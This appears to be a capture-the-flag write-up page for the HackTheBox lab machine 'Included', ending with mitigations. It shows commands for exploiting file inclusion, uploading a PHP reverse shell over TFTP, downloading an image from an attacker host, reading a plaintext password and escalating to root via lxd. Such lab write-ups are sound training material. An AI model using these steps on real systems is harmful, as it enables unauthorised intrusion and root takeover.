@@ -1,0 +1,206 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="Included">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Very Easy">
+    <meta name="machine-date" content="2026-07-30">
+    <meta name="machine-tags" content="nmap, burpsuite, lfi, tftp, udp, password-reuse, lxd">
+    <meta name="machine-description" content="Starting Point Tier 2. An unfiltered include() and open TFTP give a shell, a stray .htpasswd gives mike, and lxd gives root.">
+    <title>exo-exe // Included</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">Included</h1>
+                    <p class="post-subtitle">LFI plus an unauthenticated TFTP upload for a shell, then lxd group to root</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 30th July 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-veryeasy">Very Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, burpsuite, lfi, tftp, udp, password-reuse, lxd</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>The site loaded pages with <code>?file=</code> straight into PHP's <code>include()</code>. A UDP scan found TFTP, which needs no authentication, so we uploaded a PHP reverse shell to <code>/var/lib/tftpboot</code> and included it. A <code>.htpasswd</code> in the web root held mike's plain text password. Mike is in the <code>lxd</code> group, and a privileged container with the host's filesystem mounted gave root.</p>
+                    <h2>Enumeration</h2>
+                    <p>We start with an Nmap scan:</p>
+                    <pre><code>nmap -sC -sV -p- 10.129.41.52
+</code></pre>
+                    <pre><code>PORT   STATE SERVICE VERSION
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+| http-title: Site doesn't have a title (text/html; charset=UTF-8).
+|_Requested resource was http://10.129.41.52/?file=home.php
+|_http-server-header: Apache/2.4.29 (Ubuntu)
+</code></pre>
+                    <p>Only a web server on TCP. The redirect is the interesting part: the site loads pages through a <code>file=</code> parameter.</p>
+                    <pre><code>http://10.129.41.52/?file=home.php
+</code></pre>
+                    <p>We also ran Nikto and Gobuster to look for anything else on the web server:</p>
+                    <pre><code>nikto -h 10.129.41.52
+gobuster dir -u http://10.129.41.52/ -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt
+</code></pre>
+                    <h3>Local File Inclusion</h3>
+                    <p>We can test the parameter in Burp Suite. Changing <code>file=home.php</code> to <code>file=/etc/passwd</code> returns the password file, so there's nothing stopping us reading local files:</p>
+                    <img src="../images/machines/included/included-01.webp" alt="Included screenshot 1" loading="lazy">
+                    <p>Two users stand out at the bottom: <code>mike</code> and a <code>tftp</code> service account whose home is <code>/var/lib/tftpboot</code>.</p>
+                    <p>Using the <code>php://filter</code> wrapper we can read PHP source as Base64 rather than having it execute:</p>
+                    <pre><code>http://10.129.41.52/?file=php://filter/convert.base64-encode/resource=index.php
+</code></pre>
+                    <img src="../images/machines/included/included-02.webp" alt="Included screenshot 2" loading="lazy">
+                    <p>Decoding it shows why. <code>index.php</code> passes <code>$_GET['file']</code> straight into <code>include()</code> with no filtering at all:</p>
+                    <img src="../images/machines/included/included-03.webp" alt="Included screenshot 3" loading="lazy">
+                    <p>Usually you'd need <code>../../../</code> to climb out of the web root. Here we can use absolute paths directly:</p>
+                    <pre><code>http://10.129.41.52/?file=/etc/passwd
+</code></pre>
+                    <h3>UDP</h3>
+                    <p>The <code>tftp</code> user suggests a TFTP server, and TFTP runs over UDP, which our TCP scan wouldn't show. A UDP scan confirms it:</p>
+                    <pre><code>sudo nmap -sU 10.129.41.52 -vv
+</code></pre>
+                    <pre><code>PORT   STATE         SERVICE
+69/udp open|filtered tftp
+</code></pre>
+                    <h2>Foothold</h2>
+                    <p>Remote File Inclusion (pointing <code>file=</code> at a PHP file on our own web server) doesn't get a response, so <code>allow_url_include</code> is off. But TFTP has no authentication, so we can upload a file with it and include it locally.</p>
+                    <p>Our first attempt was a file with a one-line shell command in it. Browsing to it after uploading only displayed its contents rather than running it, because there was no <code>&lt;?php</code> tag for PHP to execute:</p>
+                    <img src="../images/machines/included/included-04.webp" alt="Included screenshot 4" loading="lazy">
+                    <p>So instead we use the premade PHP reverse shell on PwnBox, edited with our IP and port:</p>
+                    <pre><code>locate shell.php
+cp /usr/share/webshells/php/php-reverse-shell.php shell.php
+</code></pre>
+                    <p>Upload it over TFTP:</p>
+                    <pre><code>tftp 10.129.41.52
+put shell.php
+</code></pre>
+                    <p>TFTP stores uploads in its home, <code>/var/lib/tftpboot</code>, which we saw in <code>/etc/passwd</code>. With a listener running, we include the file:</p>
+                    <pre><code>nc -lnvp 1234
+http://10.129.41.52/?file=/var/lib/tftpboot/shell.php
+</code></pre>
+                    <p>That gives a shell as <code>www-data</code>.</p>
+                    <h3>Shell stabilisation</h3>
+                    <p>We only have a basic <code>$</code> shell, so we upgrade it:</p>
+                    <pre><code>python3 -c 'import pty; pty.spawn(&quot;/bin/bash&quot;)'
+</code></pre>
+                    <p>Then Ctrl+Z and:</p>
+                    <pre><code>stty raw -echo; fg;
+export TERM=xterm
+</code></pre>
+                    <h3>Moving to mike</h3>
+                    <p>Searching for passwords in the web root doesn't find anything, but there's a <code>.htpasswd</code> in <code>/var/www/html</code>:</p>
+                    <pre><code>cat /var/www/html/.htpasswd
+mike:Sheffield19
+</code></pre>
+                    <p>That's a plain text password for mike, and it works with <code>su</code>:</p>
+                    <pre><code>su mike
+</code></pre>
+                    <p>The user flag is in <code>/home/mike/user.txt</code>.</p>
+                    <h2>Privilege Escalation</h2>
+                    <p>Checking mike's groups:</p>
+                    <pre><code>groups
+mike lxd
+</code></pre>
+                    <p>Mike is in the <code>lxd</code> group, which is effectively root. Members can create containers, and a container can be made privileged and given the host's whole filesystem as a mounted disk.</p>
+                    <h3>Building an image</h3>
+                    <p>The target has no internet access, so we build a small Alpine image on our machine:</p>
+                    <pre><code>git clone https://github.com/saghul/lxd-alpine-builder.git
+cd lxd-alpine-builder
+sudo ./build-alpine
+python3 -m http.server 8000
+</code></pre>
+                    <h3>Importing it and mounting the host</h3>
+                    <p>On the target as mike, from his home directory, we download and import the image:</p>
+                    <pre><code>cd ~
+wget http://[ATTACKER IP]:8000/alpine-v3.13-x86_64.tar.gz
+lxc image import ./alpine-v3.13-x86_64.tar.gz --alias myimage
+lxc image list
+</code></pre>
+                    <p>Then we create a privileged container, attach the host's <code>/</code> at <code>/mnt/root</code>, start it and get a shell inside:</p>
+                    <pre><code>lxc init myimage mycontainer -c security.privileged=true
+lxc config device add mycontainer mydevice disk source=/ path=/mnt/root recursive=true
+lxc start mycontainer
+lxc exec mycontainer /bin/sh
+</code></pre>
+                    <p>We're root inside the container, and the host's filesystem is at <code>/mnt/root</code>, so the root flag is readable:</p>
+                    <pre><code>cat /mnt/root/root/root.txt
+</code></pre>
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>Remember to scan UDP. The TFTP server was the missing piece that turned a read-only LFI into code execution. Combining two weak services is often how a box opens up.</p>
+                    <ul>
+                        <li>Never pass request parameters directly to <code>include()</code>; use an allow-list.</li>
+                        <li>Disable TFTP or restrict it to trusted hosts.</li>
+                        <li>Don't keep plain text passwords in web-accessible files.</li>
+                        <li>Treat <code>lxd</code> group membership as root-equivalent.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
